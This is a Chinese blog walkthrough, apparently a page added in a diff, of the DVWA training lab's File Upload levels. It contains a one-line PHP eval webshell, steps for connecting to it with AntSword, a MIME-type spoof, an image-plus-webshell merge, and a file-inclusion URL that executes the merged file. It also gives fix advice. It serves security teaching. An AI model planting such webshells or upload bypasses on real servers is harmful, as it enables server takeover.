@@ -1,0 +1,593 @@
+<!doctype html><html lang=zh dir=auto data-theme=auto><head><meta charset=utf-8><meta http-equiv=X-UA-Compatible content="IE=edge"><meta name=viewport content="width=device-width,initial-scale=1,shrink-to-fit=no"><meta name=robots content="index, follow"><title>网络安全 DVWA通关指南 DVWA File Upload（文件上传） | 知识带给我们自由</title><meta name=keywords content="Web安全,网络安全,DVWA,靶场"><meta name=description content="DVWA File Upload（文件上传） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。"><meta name=author content="Yue Xuan"><link rel=canonical href=https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-upload%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/><link rel=license href=https://creativecommons.org/licenses/by-nc-sa/4.0/><meta name=copyright content="© 2026 YueXuan · CC BY-NC-SA 4.0"><link crossorigin=anonymous href=/assets/css/stylesheet.642fa370df404a9ddbaaf39dd5a2ba33df3c85fc3075a188ace480229f9ea815.css integrity="sha256-ZC+jcN9ASp3bqvOd1aK6M988hfwwdaGIrOSAIp+eqBU=" rel="preload stylesheet" as=style><link rel=icon href=https://yuexuan521.github.io/favicon.ico><link rel=icon type=image/png sizes=16x16 href=https://yuexuan521.github.io/favicon-16x16.png><link rel=icon type=image/png sizes=32x32 href=https://yuexuan521.github.io/favicon-32x32.png><link rel=apple-touch-icon href=https://yuexuan521.github.io/apple-touch-icon.png><meta name=theme-color content="#2e2e33"><meta name=msapplication-TileColor content="#2e2e33"><link rel=alternate hreflang=zh href=https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-upload%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/><noscript><style>#theme-toggle,.top-link{display:none}</style><style>@media(prefers-color-scheme:dark){:root{--theme:rgb(29, 30, 32);--entry:rgb(46, 46, 51);--primary:rgb(218, 218, 219);--secondary:rgb(155, 156, 157);--tertiary:rgb(65, 66, 68);--content:rgb(196, 196, 197);--code-block-bg:rgb(46, 46, 51);--code-bg:rgb(55, 56, 62);--border:rgb(51, 51, 51);color-scheme:dark}.list{background:var(--theme)}.toc{background:var(--entry)}}@media(prefers-color-scheme:light){.list::-webkit-scrollbar-thumb{border-color:var(--code-bg)}}</style></noscript><script>localStorage.getItem("pref-theme")==="dark"?document.querySelector("html").dataset.theme="dark":localStorage.getItem("pref-theme")==="light"?document.querySelector("html").dataset.theme="light":window.matchMedia("(prefers-color-scheme: dark)").matches?document.querySelector("html").dataset.theme="dark":document.querySelector("html").dataset.theme="light"</script><link rel=manifest href=/site.webmanifest><script defer src=/vendor/jquery/jquery.min.js></script><link rel=stylesheet href=/vendor/fancybox/jquery.fancybox.min.css><script defer src=/vendor/fancybox/jquery.fancybox.min.js></script><script async src="https://www.googletagmanager.com/gtag/js?id=G-ZJJPFY9FCD"></script><script>var doNotTrack=!1,dnt=navigator.doNotTrack||window.doNotTrack||navigator.msDoNotTrack,doNotTrack=dnt=="1"||dnt=="yes";if(!doNotTrack){window.dataLayer=window.dataLayer||[];function gtag(){dataLayer.push(arguments)}gtag("js",new Date),gtag("config","G-ZJJPFY9FCD")}</script><meta property="og:url" content="https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-upload%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/"><meta property="og:site_name" content="知识带给我们自由"><meta property="og:title" content="网络安全 DVWA通关指南 DVWA File Upload（文件上传）"><meta property="og:description" content="DVWA File Upload（文件上传） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。"><meta property="og:locale" content="zh-cn"><meta property="og:type" content="article"><meta property="article:section" content="post"><meta property="article:published_time" content="2024-09-25T12:22:56+00:00"><meta property="article:modified_time" content="2024-09-25T12:22:56+00:00"><meta property="article:tag" content="Web安全"><meta property="article:tag" content="网络安全"><meta property="article:tag" content="DVWA"><meta property="article:tag" content="靶场"><meta property="og:image" content="https://yuexuan521.github.io/images/blog/blog-232c9d97d5fd.webp"><meta name=twitter:card content="summary_large_image"><meta name=twitter:image content="https://yuexuan521.github.io/images/blog/blog-232c9d97d5fd.webp"><meta name=twitter:title content="网络安全 DVWA通关指南 DVWA File Upload（文件上传）"><meta name=twitter:description content="DVWA File Upload（文件上传） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。"><script type=application/ld+json>{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"文章","item":"https://yuexuan521.github.io/zh/post/"},{"@type":"ListItem","position":2,"name":"网络安全 DVWA通关指南 DVWA File Upload（文件上传）","item":"https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-upload%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/"}]}</script><script type=application/ld+json>{"@context":"https://schema.org","@type":"BlogPosting","headline":"网络安全 DVWA通关指南 DVWA File Upload（文件上传）","name":"网络安全 DVWA通关指南 DVWA File Upload（文件上传）","description":"DVWA File Upload（文件上传） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。","keywords":["Web安全","网络安全","DVWA","靶场"],"articleBody":"DVWA File Upload（文件上传） 参考文献\nWEB 安全靶场通关指南 修复建议 1、使用白名单限制可以上传的文件扩展名\n2、注意0x00截断攻击（PHP更新到最新版本）\n3、对上传后的文件统一随机命名，不允许用户控制扩展名\n4、上传文件的存储目录禁用执行权限\nLow1、分析网页源代码\n1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 \u003c?php if( isset( $_POST[ 'Upload' ] ) ) { // Where are we going to be writing to? $target_path = DVWA_WEB_PAGE_TO_ROOT . \"hackable/uploads/\"; $target_path .= basename( $_FILES[ 'uploaded' ][ 'name' ] ); // Can we move the file to the upload folder? if( !move_uploaded_file( $_FILES[ 'uploaded' ][ 'tmp_name' ], $target_path ) ) { // No $html .= 'Your image was not uploaded.'; } else { // Yes! $html .= \"{$target_path} succesfully uploaded!\"; } } ?\u003e \u003c?php // 检查是否接收到表单提交的“Upload”按钮 if( isset( $_POST[ 'Upload' ] ) ) { // 定义目标文件夹路径，这里假设DVWA_WEB_PAGE_TO_ROOT是一个预定义常量，指向网站根目录 $target_path = DVWA_WEB_PAGE_TO_ROOT . \"hackable/uploads/\"; // 获取上传文件的原始名称，并将其附加到目标路径上，以构建完整的文件存储路径 $target_path .= basename( $_FILES[ 'uploaded' ][ 'name' ] ); // 使用PHP内置函数move_uploaded_file尝试将临时文件移动到目标路径 if( !move_uploaded_file( $_FILES[ 'uploaded' ][ 'tmp_name' ], $target_path ) ) { // 如果文件未成功移动（例如，由于权限问题或文件大小超出限制等），输出错误信息 $html .= 'Your image was not uploaded.'; } else { // 文件成功上传至指定位置，输出成功信息 $html .= \"{$target_path} successfully uploaded!\"; } } // 注解： // 上述代码实现了一个简单的文件上传功能，但缺少必要的安全验证，如文件类型检查、文件大小限制以及防止文件名注入攻击等。 // 在实际生产环境中，应在将文件移动到目标路径之前，添加详细的验证和清理步骤以确保上传行为的安全性。 ?\u003e 2、Low级别没有对上传的文件进行任何限制，我们可以直接上传一句话木马，然后使用中国蚁剑连接。\n1 \u003c?php @eval($_POST['attack']) ?\u003e 使用蚁剑连接一句话木马\n启动AntSword应用后，在界面的任意空白区域点击鼠标右键，这时会出现一个菜单。在弹出的菜单中，选择「添加数据」选项。 进入到添加数据的页面，根据屏幕提示填写所需的信息。确保每一项必填内容都已正确无误地填写完毕，点击「测试连接」按钮，检查连接是否成功。 填写完成后，点击页面中的「添加」按钮，这时候你刚刚输入的信息会被保存为一个新的Shell条目，并能在数据管理列表中看到它。 接下来，双击这个新添加的Shell条目，系统将带你进入该Shell对应的文件管理界面，从而可以进一步操作和管理相关文件。 连接木马成功后，直接获取Webshell，可以在服务器上进行任意操作。\nMedium1、分析网页源代码\n1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62 63 64 65 66 67 68 69 70 71 72 73 74 75 \u003c?php if( isset( $_POST[ 'Upload' ] ) ) { // Where are we going to be writing to? $target_path = DVWA_WEB_PAGE_TO_ROOT . \"hackable/uploads/\"; $target_path .= basename( $_FILES[ 'uploaded' ][ 'name' ] ); // File information $uploaded_name = $_FILES[ 'uploaded' ][ 'name' ]; $uploaded_type = $_FILES[ 'uploaded' ][ 'type' ]; $uploaded_size = $_FILES[ 'uploaded' ][ 'size' ]; // Is it an image? if( ( $uploaded_type == \"image/jpeg\" || $uploaded_type == \"image/png\" ) \u0026\u0026 ( $uploaded_size \u003c 100000 ) ) { // Can we move the file to the upload folder? if( !move_uploaded_file( $_FILES[ 'uploaded' ][ 'tmp_name' ], $target_path ) ) { // No $html .= 'Your image was not uploaded.'; } else { // Yes! $html .= \"{$target_path} succesfully uploaded!\"; } } else { // Invalid file $html .= 'Your image was not uploaded. We can only accept JPEG or PNG images.'; } } ?\u003e \u003c?php // 检查是否设置了 'Upload' POST 参数，这通常意味着文件上传表单已被提交 if( isset( $_POST[ 'Upload' ] ) ) { // 设置目标上传路径，结合DVWA_WEB_PAGE_TO_ROOT常量定位到uploads目录下 $target_path = DVWA_WEB_PAGE_TO_ROOT . \"hackable/uploads/\"; // 使用原始文件名构建完整的文件保存路径 $target_path .= basename( $_FILES[ 'uploaded' ][ 'name' ] ); // 获取上传文件的信息 $uploaded_name = $_FILES[ 'uploaded' ][ 'name' ]; // 文件名 $uploaded_type = $_FILES[ 'uploaded' ][ 'type' ]; // 文件类型（MIME类型） $uploaded_size = $_FILES[ 'uploaded' ][ 'size' ]; // 文件大小 // 检查文件是否为允许的图像格式（JPEG或PNG）且文件大小小于100KB if( ( $uploaded_type == \"image/jpeg\" || $uploaded_type == \"image/png\" ) \u0026\u0026 ( $uploaded_size \u003c 100000 ) ) { // 尝试将上传的临时文件移动到指定的目标路径 if( !move_uploaded_file( $_FILES[ 'uploaded' ][ 'tmp_name' ], $target_path ) ) { // 如果文件无法移动（可能是权限问题或路径错误），输出错误信息 $html .= 'Your image was not uploaded.'; } else { // 文件成功上传，输出成功信息及上传后的文件路径 $html .= \"{$target_path} successfully uploaded!\"; } } else { // 如果文件不是允许的类型或超过大小限制，输出错误信息 $html .= 'Your image was not uploaded. We can only accept JPEG or PNG images.'; } } ?\u003e Medium级别限制上传文件类型只能为JPEG或PNG，同时限制文件大小不能超过100KB。这个时候再上传一句话木马，会提示上传失败。\n2、使用Burp Suite抓取一句话木马文件上传的包，发现上传的PHP文件类型在包里。\n修改1.php文件的文件类型为“image/png”，然后Foward。\n1 Content-Type: image/png; 虽然我们上传的文件是PHP文件，但还是可以通过修改网页HTTP报文中文件类型，来绕过网页白名单检查。\nHigh1、分析网页源代码\n1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62 63 64 65 66 67 68 69 70 71 72 73 74 75 76 77 78 \u003c?php if( isset( $_POST[ 'Upload' ] ) ) { // Where are we going to be writing to? $target_path = DVWA_WEB_PAGE_TO_ROOT . \"hackable/uploads/\"; $target_path .= basename( $_FILES[ 'uploaded' ][ 'name' ] ); // File information $uploaded_name = $_FILES[ 'uploaded' ][ 'name' ]; $uploaded_ext = substr( $uploaded_name, strrpos( $uploaded_name, '.' ) + 1); $uploaded_size = $_FILES[ 'uploaded' ][ 'size' ]; $uploaded_tmp = $_FILES[ 'uploaded' ][ 'tmp_name' ]; // Is it an image? if( ( strtolower( $uploaded_ext ) == \"jpg\" || strtolower( $uploaded_ext ) == \"jpeg\" || strtolower( $uploaded_ext ) == \"png\" ) \u0026\u0026 ( $uploaded_size \u003c 100000 ) \u0026\u0026 getimagesize( $uploaded_tmp ) ) { // Can we move the file to the upload folder? if( !move_uploaded_file( $uploaded_tmp, $target_path ) ) { // No $html .= 'Your image was not uploaded.'; } else { // Yes! $html .= \"{$target_path} succesfully uploaded!\"; } } else { // Invalid file $html .= 'Your image was not uploaded. We can only accept JPEG or PNG images.'; } } ?\u003e \u003c?php // 检查是否设置了 'Upload' POST 参数，表明文件上传表单已被提交 if( isset( $_POST[ 'Upload' ] ) ) { // 设置文件上传的目标目录，结合DVWA_WEB_PAGE_TO_ROOT常量定位到uploads文件夹 $target_path = DVWA_WEB_PAGE_TO_ROOT . \"hackable/uploads/\"; // 从上传文件名中提取文件的基本名称，包括其扩展名，用于构建完整的目标文件路径 $target_path .= basename( $_FILES[ 'uploaded' ][ 'name' ] ); // 获取上传文件的详细信息 $uploaded_name = $_FILES[ 'uploaded' ][ 'name' ]; // 原始文件名 $uploaded_ext = substr( $uploaded_name, strrpos( $uploaded_name, '.' ) + 1); // 文件扩展名，通过查找最后一个点的位置来提取 $uploaded_size = $_FILES[ 'uploaded' ][ 'size' ]; // 文件大小（字节） $uploaded_tmp = $_FILES[ 'uploaded' ][ 'tmp_name' ]; // 上传文件的临时存储路径 // 检查文件扩展名是否为允许的图像格式（不区分大小写），文件大小是否小于100KB，并确认是有效的图像文件 if( ( strtolower( $uploaded_ext ) == \"jpg\" || strtolower( $uploaded_ext ) == \"jpeg\" || strtolower( $uploaded_ext ) == \"png\" ) \u0026\u0026 ( $uploaded_size \u003c 100000 ) \u0026\u0026 getimagesize( $uploaded_tmp ) ) { // 使用getimagesize()确保文件是可识别的图像 // 尝试将上传的临时文件移动到指定的目标路径 if( !move_uploaded_file( $uploaded_tmp, $target_path ) ) { // 如果文件未能成功移动（可能因权限问题或路径错误），输出错误信息 $html .= 'Your image was not uploaded.'; } else { // 文件成功上传，输出包含文件路径的成功信息 $html .= \"{$target_path} successfully uploaded!\"; } } else { // 如果文件扩展名不符、过大或不是有效的图像文件，输出错误信息 $html .= 'Your image was not uploaded. We can only accept JPEG or PNG images.'; } } ?\u003e getimagesize()函数，用于获取图像文件的大小以及相关信息。该函数会检查图片文件头，如果不存在或不是一个有效的图像文件则报错。\n1、我们可以准备一张图片和一句话木马的文件，通过 copy 命令将两个文件合并成一个文件。\n1 copy muma.png/b + muma.php/a 1.png 文件上传成功\n2、但此时2.jpg是个图像文件，无法使用蚁剑连接。我们需要将2.jpg作为php文件执行，使用文件包含漏洞( File Inclusion)，构造payload。\n1 http://dvwa/vulnerabilities/fi/?page=file:///D:\\phpstudy_pro\\WWW\\DVWA-master\\hackable\\uploads\\1.png Impossible 1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 37 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 61 62 \u003c?php if( isset( $_POST[ 'Upload' ] ) ) { // Check Anti-CSRF token checkToken( $_REQUEST[ 'user_token' ], $_SESSION[ 'session_token' ], 'index.php' ); // File information $uploaded_name = $_FILES[ 'uploaded' ][ 'name' ]; $uploaded_ext = substr( $uploaded_name, strrpos( $uploaded_name, '.' ) + 1); $uploaded_size = $_FILES[ 'uploaded' ][ 'size' ]; $uploaded_type = $_FILES[ 'uploaded' ][ 'type' ]; $uploaded_tmp = $_FILES[ 'uploaded' ][ 'tmp_name' ]; // Where are we going to be writing to? $target_path = DVWA_WEB_PAGE_TO_ROOT . 'hackable/uploads/'; //$target_file = basename( $uploaded_name, '.' . $uploaded_ext ) . '-'; $target_file = md5( uniqid() . $uploaded_name ) . '.' . $uploaded_ext; $temp_file = ( ( ini_get( 'upload_tmp_dir' ) == '' ) ? ( sys_get_temp_dir() ) : ( ini_get( 'upload_tmp_dir' ) ) ); $temp_file .= DIRECTORY_SEPARATOR . md5( uniqid() . $uploaded_name ) . '.' . $uploaded_ext; // Is it an image? if( ( strtolower( $uploaded_ext ) == 'jpg' || strtolower( $uploaded_ext ) == 'jpeg' || strtolower( $uploaded_ext ) == 'png' ) \u0026\u0026 ( $uploaded_size \u003c 100000 ) \u0026\u0026 ( $uploaded_type == 'image/jpeg' || $uploaded_type == 'image/png' ) \u0026\u0026 getimagesize( $uploaded_tmp ) ) { // Strip any metadata, by re-encoding image (Note, using php-Imagick is recommended over php-GD) if( $uploaded_type == 'image/jpeg' ) { $img = imagecreatefromjpeg( $uploaded_tmp ); imagejpeg( $img, $temp_file, 100); } else { $img = imagecreatefrompng( $uploaded_tmp ); imagepng( $img, $temp_file, 9); } imagedestroy( $img ); // Can we move the file to the web root from the temp folder? if( rename( $temp_file, ( getcwd() . DIRECTORY_SEPARATOR . $target_path . $target_file ) ) ) { // Yes! $html .= \"${target_file} succesfully uploaded!\"; } else { // No $html .= 'Your image was not uploaded.'; } // Delete any temp files if( file_exists( $temp_file ) ) unlink( $temp_file ); } else { // Invalid file $html .= 'Your image was not uploaded. We can only accept JPEG or PNG images.'; } } // Generate Anti-CSRF token generateSessionToken(); ?\u003e ","wordCount":"3097","inLanguage":"zh","image":"https://yuexuan521.github.io/images/blog/blog-232c9d97d5fd.webp","datePublished":"2024-09-25T12:22:56Z","dateModified":"2024-09-25T12:22:56Z","author":{"@type":"Person","name":"Yue Xuan"},"mainEntityOfPage":{"@type":"WebPage","@id":"https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-upload%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/"},"publisher":{"@type":"Organization","name":"知识带给我们自由","logo":{"@type":"ImageObject","url":"https://yuexuan521.github.io/favicon.ico"}}}</script></head><body id=top><a class=skip-link href=#main>跳到正文</a>
+<script>localStorage.getItem("pref-theme")==="dark"?document.body.classList.add("dark"):localStorage.getItem("pref-theme")==="light"?document.body.classList.remove("dark"):window.matchMedia("(prefers-color-scheme: dark)").matches&&document.body.classList.add("dark")</script><header class=header><nav class=nav aria-label=主导航><div class=logo><a href=https://yuexuan521.github.io/zh/ accesskey=h title="YueXuan (Alt + H)"><img src=https://yuexuan521.github.io/apple-touch-icon.png alt=YueXuan height=35>YueXuan</a><div class=logo-switches><button id=theme-toggle accesskey=t title="切换深浅色 (Alt + T)" aria-label=切换深浅色主题>
+<svg id="moon" width="24" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12.79A9 9 0 1111.21 3 7 7 0 0021 12.79z"/></svg>
+<svg id="sun" width="24" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="5"/><line x1="12" y1="1" x2="12" y2="3"/><line x1="12" y1="21" x2="12" y2="23"/><line x1="4.22" y1="4.22" x2="5.64" y2="5.64"/><line x1="18.36" y1="18.36" x2="19.78" y2="19.78"/><line x1="1" y1="12" x2="3" y2="12"/><line x1="21" y1="12" x2="23" y2="12"/><line x1="4.22" y1="19.78" x2="5.64" y2="18.36"/><line x1="18.36" y1="5.64" x2="19.78" y2="4.22"/></svg></button></div></div><button class=menu-toggle type=button aria-label=打开导航菜单 aria-expanded=false aria-controls=menu>
+<span></span><span></span><span></span></button><ul id=menu><li class=dropdown><a class=dropdown-toggle href=https://yuexuan521.github.io/zh/categories/ aria-haspopup=true aria-expanded=false title=系列><span>系列▾</span></a><div class="menu-more-content dropdown-content"><a href=https://yuexuan521.github.io/zh/categories/ctf/ title=CTF><span>CTF
+</span></a><a href=https://yuexuan521.github.io/zh/categories/yuexuan%E7%AE%97%E6%B3%95/ title=YueXuan算法><span>YueXuan算法
+</span></a><a href=https://yuexuan521.github.io/zh/categories/dvwa%E9%9D%B6%E5%9C%BA/ title=DVWA靶场><span>DVWA靶场
+</span></a><a href=https://yuexuan521.github.io/zh/categories/ccna/ title=CCNA><span>CCNA
+</span></a><a href=https://yuexuan521.github.io/zh/categories/%E4%B8%93%E5%8D%87%E6%9C%AC/ title=专升本><span>专升本
+</span></a><a href=https://yuexuan521.github.io/zh/categories/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/ title=渗透测试><span>渗透测试
+</span></a><a href=https://yuexuan521.github.io/zh/categories/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/ title=应急响应><span>应急响应
+</span></a><a href=https://yuexuan521.github.io/zh/categories/%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2/ title=网络攻防><span>网络攻防
+</span></a><a href=https://yuexuan521.github.io/zh/categories/%E6%95%B0%E5%AD%97%E5%8F%96%E8%AF%81/ title=数字取证><span>数字取证
+</span></a><a href=https://yuexuan521.github.io/zh/categories/%E5%85%A5%E4%BE%B5%E6%A3%80%E6%B5%8B%E6%8A%80%E6%9C%AF/ title=入侵检测技术><span>入侵检测技术</span></a></div></li><li><a href=https://yuexuan521.github.io/zh/archives/ title=归档><span>归档</span></a></li><li><a href=https://yuexuan521.github.io/zh/search/ title=搜索><span>搜索</span></a></li><li><a href=https://yuexuan521.github.io/zh/tags/ title=标签><span>标签</span></a></li><li><a href=https://yuexuan521.github.io/zh/about_me_zh/ title=关于><span>关于</span></a></li><li><a href=https://yuexuan521.github.io/zh/index.xml title=RSS><span>RSS</span></a></li></ul></nav></header><main class=main id=main tabindex=-1><article class=post-single><header class=post-header><div class=breadcrumbs><a href=https://yuexuan521.github.io/zh/>主页</a>&nbsp;»&nbsp;<a href=https://yuexuan521.github.io/zh/post/>文章</a></div><h1 class="post-title entry-hint-parent">网络安全 DVWA通关指南 DVWA File Upload（文件上传）</h1><div class=post-description>DVWA File Upload（文件上传） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</div><div class=post-meta><span title='2024-09-25 12:22:56 +0000 UTC'>2024年9月25日</span>&nbsp;·&nbsp;<span>7 分钟</span>&nbsp;·&nbsp;<span>3097 字</span>&nbsp;|&nbsp;<span>
+<a href=https://github.com/yuexuan521/yuexuan521.github.io/blob/master/content/zh/post/DVWA%e9%9d%b6%e5%9c%ba/%e7%bd%91%e7%bb%9c%e5%ae%89%e5%85%a8%20DVWA%e9%80%9a%e5%85%b3%e6%8c%87%e5%8d%97%20DVWA%20File%20Upload%ef%bc%88%e6%96%87%e4%bb%b6%e4%b8%8a%e4%bc%a0%ef%bc%89.md rel="noopener noreferrer edit" target=_blank>改进此页</a></span></div></header><aside id=toc-container class="toc-container wide"><div class=toc><details><summary accesskey=c title="(Alt + C)"><span class=details>目录</span></summary><div class=inner><nav id=TableOfContents><ul class=toc-list><li><a href=#dvwa-file-upload文件上传>DVWA File Upload（文件上传）</a><ul class=toc-list><li><a href=#修复建议>修复建议</a></li></ul></li><li><a href=#low>Low</a></li><li><a href=#medium>Medium</a></li><li><a href=#high>High</a></li><li><a href=#impossible>Impossible</a></li></ul></nav></div></details></div></aside><script>let activeElement,elements;window.addEventListener("DOMContentLoaded",function(){checkTocPosition(),elements=document.querySelectorAll("h1[id],h2[id],h3[id],h4[id],h5[id],h6[id]"),elements.length>0&&window.addEventListener("scroll",()=>{activeElement=elements[0];const e=checkActiveElement(elements);if(e){document.querySelectorAll(".toc .active").forEach(e=>{e.classList.remove("active")});const t=document.querySelector(`.toc a[href="#${e}"]`);t&&t.classList.add("active")}},{passive:!0})});function checkActiveElement(e){let t;const n=100;return e.forEach(e=>{window.pageYOffset>=e.offsetTop-n&&(t=e.id)}),t||e[0].id}function checkTocPosition(){const e=document.body.scrollWidth,t=650,n=250,s=20;e-t-n*2-s*4>0?document.getElementById("toc-container").classList.add("wide"):document.getElementById("toc-container").classList.remove("wide")}</script><div class=post-content><h2 id=dvwa-file-upload文件上传>DVWA File Upload（文件上传）<a hidden class=anchor aria-hidden=true href=#dvwa-file-upload文件上传>#</a></h2><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-232c9d97d5fd.webp><img src=/images/blog/blog-232c9d97d5fd.webp alt="DVWA 标志（文章封面）" loading=eager decoding=async fetchpriority=high width=1600 height=1019></a></p><hr><p>参考文献</p><ul><li><a href=https://www.cnblogs.com/linfangnan/p/13994655.html#dvwa-%E9%9D%B6%E5%9C%BA target=_blank rel="noopener noreferrer">WEB 安全靶场通关指南</a></li></ul><hr><blockquote><h3 id=修复建议>修复建议<a hidden class=anchor aria-hidden=true href=#修复建议>#</a></h3><blockquote><p>1、使用白名单限制可以上传的文件扩展名</p><p>2、注意0x00截断攻击（PHP更新到最新版本）</p><p>3、对上传后的文件统一随机命名，不允许用户控制扩展名</p><p>4、上传文件的存储目录禁用执行权限</p></blockquote></blockquote><h2 id=low>Low<a hidden class=anchor aria-hidden=true href=#low>#</a></h2><p>1、分析网页源代码</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span><span class=lnt>19
+</span><span class=lnt>20
+</span><span class=lnt>21
+</span><span class=lnt>22
+</span><span class=lnt>23
+</span><span class=lnt>24
+</span><span class=lnt>25
+</span><span class=lnt>26
+</span><span class=lnt>27
+</span><span class=lnt>28
+</span><span class=lnt>29
+</span><span class=lnt>30
+</span><span class=lnt>31
+</span><span class=lnt>32
+</span><span class=lnt>33
+</span><span class=lnt>34
+</span><span class=lnt>35
+</span><span class=lnt>36
+</span><span class=lnt>37
+</span><span class=lnt>38
+</span><span class=lnt>39
+</span><span class=lnt>40
+</span><span class=lnt>41
+</span><span class=lnt>42
+</span><span class=lnt>43
+</span><span class=lnt>44
+</span><span class=lnt>45
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=o>&lt;?</span><span class=nx>php</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=k>if</span><span class=p>(</span> <span class=nx>isset</span><span class=p>(</span> <span class=nv>$_POST</span><span class=p>[</span> <span class=s1>&#39;Upload&#39;</span> <span class=p>]</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>	<span class=c1>// Where are we going to be writing to?
+</span></span></span><span class=line><span class=cl>	<span class=nv>$target_path</span>  <span class=o>=</span> <span class=nx>DVWA_WEB_PAGE_TO_ROOT</span> <span class=o>.</span> <span class=s2>&#34;hackable/uploads/&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$target_path</span> <span class=o>.=</span> <span class=nx>basename</span><span class=p>(</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;name&#39;</span> <span class=p>]</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// Can we move the file to the upload folder?
+</span></span></span><span class=line><span class=cl>	<span class=k>if</span><span class=p>(</span> <span class=o>!</span><span class=nx>move_uploaded_file</span><span class=p>(</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;tmp_name&#39;</span> <span class=p>],</span> <span class=nv>$target_path</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>		<span class=c1>// No
+</span></span></span><span class=line><span class=cl>		<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl>	<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>		<span class=c1>// Yes!
+</span></span></span><span class=line><span class=cl>		<span class=nv>$html</span> <span class=o>.=</span> <span class=s2>&#34;&lt;pre&gt;</span><span class=si>{</span><span class=nv>$target_path</span><span class=si>}</span><span class=s2> succesfully uploaded!&lt;/pre&gt;&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=cp>?&gt;</span><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>&lt;?php
+</span></span></span><span class=line><span class=cl><span class=err>// 检查是否接收到表单提交的“Upload”按钮
+</span></span></span><span class=line><span class=cl><span class=err>if( isset( $_POST[ &#39;Upload&#39; ] ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>    // 定义目标文件夹路径，这里假设DVWA_WEB_PAGE_TO_ROOT是一个预定义常量，指向网站根目录
